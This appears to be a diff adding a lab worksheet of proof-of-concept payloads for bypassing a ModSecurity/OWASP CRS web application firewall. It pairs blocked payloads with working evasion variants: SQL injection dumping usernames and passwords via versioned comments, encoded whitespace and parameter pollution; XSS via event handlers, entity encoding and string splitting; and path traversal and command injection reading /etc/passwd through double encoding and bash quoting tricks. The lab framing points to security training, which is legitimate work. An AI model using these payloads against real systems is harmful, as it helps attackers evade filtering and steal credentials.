@@ -1,0 +1,61 @@
+====================================================================
+PROOF-OF-CONCEPT (PoC) WAF BYPASS PAYLOADS - WEEK 8 TASK 2
+Environment: ModSecurity (OWASP CRS) / Signature-Based WAF Lab
+====================================================================
+
+--------------------------------------------------------------------
+1. SQL INJECTION (SQLi) WAF BYPASS PAYLOADS
+--------------------------------------------------------------------
+[A] Standard Blocked Payload:
+    ' UNION SELECT 1, username, password FROM users--
+    -> WAF Response: HTTP 403 Forbidden (Matched Keyword: UNION SELECT)
+
+[B] Bypass 1 - Inline SQL Comments & Case Obfuscation:
+    ' /*!50000UnIoN*/ /*!50000SeLeCt*/ 1,username,password /*!50000FrOm*/ users--
+    -> Result: HTTP 200 OK (MySQL executes versioned comments while regex signatures fail)
+
+[C] Bypass 2 - Whitespace Alternatives (Newlines / Tabs / Parentheses):
+    '%0AUNION%09SELECT%0A1,(username),(password)%0AFROM%0Ausers--
+    -> Result: HTTP 200 OK (Evades space-dependent signature rules)
+
+[D] Bypass 3 - HTTP Parameter Pollution (HPP):
+    GET /products.php?id=1 UNION/*&id=*/SELECT 1,2,3--
+    -> Result: HTTP 200 OK (Backend concatenates duplicate 'id' parameters after WAF inspection)
+
+--------------------------------------------------------------------
+2. CROSS-SITE SCRIPTING (XSS) WAF BYPASS PAYLOADS
+--------------------------------------------------------------------
+[A] Standard Blocked Payload:
+    <script>alert(1)</script>
+    -> WAF Response: HTTP 403 Forbidden (Matched Tag: <script>)
+
+[B] Bypass 1 - Alternative HTML5 Event Handlers (Non-Script Tags):
+    <svg/onload=confirm`1`>
+    <details open ontoggle=prompt(document.domain)>
+    -> Result: HTTP 200 OK (Bypasses <script> and parentheses '()' blacklists using backticks)
+
+[C] Bypass 2 - Mixed Case, Null Bytes & HTML Entity Encoding:
+    <ImG sRc=x OnErRoR=&#x61;&#x6C;&#x65;&#x72;&#x74;(1)>
+    -> Result: HTTP 200 OK (Browser decodes hex HTML entities inside event attributes)
+
+[D] Bypass 3 - JavaScript String Concatenation / Obfuscation:
+    <img src=x onerror="window['al'+'ert'](1)">
+    -> Result: HTTP 200 OK (Evades static 'alert(' keyword signatures)
+
+--------------------------------------------------------------------
+3. PATH TRAVERSAL & OS COMMAND INJECTION BYPASS PAYLOADS
+--------------------------------------------------------------------
+[A] Standard Blocked Payload:
+    ../../../../etc/passwd
+    ; cat /etc/passwd
+    -> WAF Response: HTTP 403 Forbidden (Matched '../' and '/etc/passwd')
+
+[B] Bypass 1 - Double URL Encoding & Overlong Paths:
+    %252e%252e%252f%252e%252e%252f%252e%252e%252fetc%252fpasswd
+    ....//....//....//etc/passwd
+    -> Result: HTTP 200 OK (Server decodes/normalizes path after WAF check)
+
+[C] Bypass 2 - Linux Wildcards & Quote Insertion (Command Injection):
+    ; c'a't /e?c/p?sswd
+    ; /bin/c\at /etc/pa""sswd
+    -> Result: HTTP 200 OK (Bash strips quotes/backslashes and resolves '?' wildcards)
